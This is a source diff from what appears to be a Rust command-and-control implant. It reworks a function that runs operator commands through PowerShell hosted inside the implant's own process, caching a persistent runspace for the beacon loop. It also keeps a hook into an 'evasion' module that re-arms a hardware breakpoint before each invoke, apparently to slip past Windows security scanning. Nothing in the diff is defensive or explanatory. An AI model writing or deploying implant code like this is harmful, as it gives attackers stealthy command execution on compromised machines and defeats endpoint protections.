@@ -19,6 +19,7 @@
 
 use base64::{engine::general_purpose::STANDARD as B64, Engine};
 use rustclr::PowerShell;
+use std::cell::RefCell;
 use std::ffi::c_void;
 use std::io::{Read, Write};
 use std::os::windows::process::CommandExt;
@@ -81,22 +82,42 @@ pub fn run(cmd: &str) -> String {
 }
 
 // ── In-process PowerShell ─────────────────────────────────────────────────────
+//
+// One PowerShell (and its hosted CLR + persistent runspace) is created on
+// first use and cached in a thread-local for the lifetime of the process.
+// The beacon loop is single-threaded, so this is effectively a singleton;
+// thread_local! avoids the Send + Sync bounds that PowerShell's raw VARIANT
+// fields cannot satisfy. If execute() ever panics, the cached instance is
+// dropped (runspace closes) and the next call re-initialises a fresh one.
+
+thread_local! {
+    static PS: RefCell<Option<PowerShell>> = RefCell::new(None);
+}
 
 fn ps_exec(cmd: &str) -> String {
-    let mut ps = match PowerShell::new() {
-        Ok(p)  => p,
-        Err(e) => return format!("clr init error: {e}"),
+    // Take the cached instance, or initialise a new one on first use.
+    let mut ps = match PS.with(|c| c.borrow_mut().take()) {
+        Some(p) => p,
+        None => match PowerShell::new() {
+            Ok(mut p) => {
+                // Register rearm() as a pre-invoke hook so the hardware
+                // breakpoint is set immediately before Pipeline.Invoke(),
+                // not early where CLR work can clear the debug registers.
+                p.set_pre_invoke(crate::evasion::rearm);
+                p
+            }
+            Err(e) => return format!("clr init error: {e}"),
+        },
     };
 
-    // Register rearm() as a pre-invoke hook so the hardware breakpoint is
-    // set immediately before Pipeline.Invoke(), not early where CLR work
-    // can clear the debug registers.
-    ps.set_pre_invoke(crate::evasion::rearm);
-
-    match ps.execute(cmd) {
+    let out = match ps.execute(cmd) {
         Ok(out) => if out.trim().is_empty() { "OK".to_string() } else { out },
         Err(e)  => format!("ps error: {e}"),
-    }
+    };
+
+    // Return the instance to the cache for reuse on the next command.
+    PS.with(|c| *c.borrow_mut() = Some(ps));
+    out
 }
 
 // ── Control handlers (identical to os_shell/exec.rs) ─────────────────────────
